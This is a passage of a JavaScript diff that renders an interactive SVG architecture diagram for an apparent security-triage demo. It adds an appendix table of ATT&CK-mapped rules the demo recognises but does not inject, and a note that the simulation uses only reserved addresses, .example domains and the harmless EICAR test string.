+    if(Math.abs(dx) > NW*0.6){
+      const right = dx > 0;
+      ax = right ? px(a)+NW : px(a);      ay = py(a)+NH/2;
+      bx = right ? px(b)   : px(b)+NW;    by = py(b)+NH/2;
+      const mx = (ax+bx)/2;
+      d = "M "+ax+" "+ay+" H "+mx+" V "+by+" H "+bx;
+      /* sit the label above the higher of the two boxes so a label wider than
+         the gap spills over empty canvas rather than over box text */
+      lx = mx; ly = Math.min(ay,by) - NH/2 - 7; anchor = "middle";
+    } else {
+      const down = py(b) > py(a);
+      ax = px(a)+NW/2; ay = down ? py(a)+NH : py(a);
+      bx = px(b)+NW/2; by = down ? py(b)    : py(b)+NH;
+      d = "M "+ax+" "+ay+" V "+((ay+by)/2)+" H "+bx+" V "+by;
+      lx = Math.max(ax,bx) + 9; ly = (ay+by)/2 - 4; anchor = "start";
+    }
+    return {d, lx, ly, anchor};
+  };
+
+  const hasEdgeDetail = k => !!(topo.edgeDetail && topo.edgeDetail[k]);
+  const edges = topo.edges.map(e => {
+    const a = byId[e.from], b = byId[e.to];
+    if(!a || !b) return "";
+    const r = route(a,b), key = e.from+">"+e.to;
+    const dash = e.dash ? ' stroke-dasharray="5 4"' : '';
+    if(!hasEdgeDetail(key)){
+      /* plain connector — not clickable, since there is nothing to reveal */
+      return '<g class="edgeg plain">'
+        +  '<path class="ln" d="'+r.d+'"'+dash+'/>'
+        +  '<text class="el" x="'+r.lx+'" y="'+r.ly+'" text-anchor="'+r.anchor+'">'+esc(e.label)+'</text>'
+        +  '</g>';
+    }
+    const on = selKey===key ? " on" : "";
+    return '<g class="edgeg on-able'+on+'" data-key="'+key+'" tabindex="0" role="button" aria-label="connection: '+esc(e.label)+'">'
+      +  '<path class="hit" d="'+r.d+'"/>'
+      +  '<path class="ln" d="'+r.d+'"'+dash+'/>'
+      +  '<text class="el" x="'+r.lx+'" y="'+r.ly+'" text-anchor="'+r.anchor+'">'+esc(e.label)+'</text>'
+      +  '</g>';
+  }).join("");
+
+  const nodes = topo.nodes.map(n => {
+    const on = selKey===n.id ? " on" : "";
+    return '<g class="nodeg k-'+n.kind+on+'" data-key="'+n.id+'" transform="translate('+px(n)+','+py(n)+')" tabindex="0" role="button" aria-label="'+esc(n.label)+' — '+esc(n.sub)+'">'
+      +  '<rect class="box" width="'+NW+'" height="'+NH+'" rx="2"/>'
+      +  '<rect class="bar" width="3" height="'+NH+'" rx="1"/>'
+      +  '<text class="nl" x="13" y="20">'+esc(n.label)+'</text>'
+      +  '<text class="ns" x="13" y="34">'+esc(n.sub)+'</text>'
+      +  '</g>';
+  }).join("");
+
+  canvas.innerHTML =
+    '<svg viewBox="0 0 '+W+' '+H+'" xmlns="http://www.w3.org/2000/svg" role="img" aria-label="Architecture of this technique">'
+    + '<defs>'
+    +   '<marker id="ah" viewBox="0 0 8 8" refX="7" refY="4" markerWidth="7" markerHeight="7" orient="auto-start-reverse">'
+    +     '<path d="M0 0 L8 4 L0 8 z" fill="var(--line)"/></marker>'
+    +   '<marker id="ahx" viewBox="0 0 8 8" refX="7" refY="4" markerWidth="7" markerHeight="7" orient="auto-start-reverse">'
+    +     '<path d="M0 0 L8 4 L0 8 z" fill="var(--accent)"/></marker>'
+    + '</defs>' + edges + nodes + '</svg>';
+
+  const detailFor = k => (topo.detail && topo.detail[k]) || (topo.edgeDetail && topo.edgeDetail[k]) || null;
+
+  const pick = k => {
+    const d = detailFor(k);
+    if(!d) return;
+    selKey = k;
+    canvas.querySelectorAll(".nodeg,.edgeg").forEach(g => g.classList.toggle("on", g.dataset.key === k));
+    const n = byId[k];
+    const tag = n && KIND[n.kind]
+      ? '<span class="kindtag" style="color:'+KIND[n.kind][1]+'">'+KIND[n.kind][0]+'</span>'
+      : '<span class="kindtag">connection</span>';
+    side.innerHTML = tag + '<h5>'+d.t+'</h5><p class="role">'+d.r+'</p><pre>'+esc(d.c)+'</pre>';
+  };
+
+  canvas.querySelectorAll(".nodeg,.edgeg.on-able").forEach(g => {
+    g.addEventListener("click", () => pick(g.dataset.key));
+    g.addEventListener("keydown", ev => {
+      if(ev.key === "Enter" || ev.key === " "){ ev.preventDefault(); pick(g.dataset.key); }
+    });
+  });
+
+  pick(detailFor(selKey) ? selKey : topo.nodes[0].id);
+}
+
+document.getElementById("q").addEventListener("input", e => {
+  filter = e.target.value;
+  const vis = visible();
+  if(vis.length && !vis.some(t => t.id === current)) current = vis[0].id, selKey = null;
+  renderNav(); renderPage();
+});
+
+renderNav(); renderPage();
+
+/* appendix: recognised-but-not-injected rules, rendered once under the page */
+const app = document.createElement("div");
+app.className = "page";
+app.style.marginTop = "20px";
+app.innerHTML = `
+  <div class="page-head">
+    <div class="rulename">Recognised but not injected</div>
+    <p class="subline">Six further rules exist in the ATT&amp;CK map, so the triage engine will classify them correctly if a real sensor sends them — but no demo scenario raises them. Twenty rules mapped, fourteen injectable.</p>
+  </div>
+  <div class="sec"><div class="tw"><table>
+    <thead><tr><th>Rule</th><th>ATT&amp;CK</th><th>Tactic</th><th>What it is</th></tr></thead>
+    <tbody>${EXTRA.map(r=>`<tr><td class="m">${r[0]}</td><td class="m">${r[1]}</td><td>${r[2]}</td><td>${r[3]}</td></tr>`).join("")}</tbody>
+  </table></div></div>
+  <div class="sec">
+    <div class="sec-h">Safety of the simulation</div>
+    <p>Nothing in this demo is live malware. Addresses come from the documentation ranges reserved by RFC 5737 (<code>203.0.113.0/24</code>, <code>198.51.100.0/24</code>, <code>192.0.2.0/24</code>) and route nowhere. Domains use the reserved <code>.example</code> suffix. Hashes are fabricated with one exception — <code>275a021b…</code> is the EICAR test string, an industry-standard harmless file that scanners agree to flag. Containment actions write state to SQLite against simulated firewall, EDR and identity providers; no device is ever touched.</p>
+  </div>`;
+document.querySelector("main").appendChild(app);
+</script>
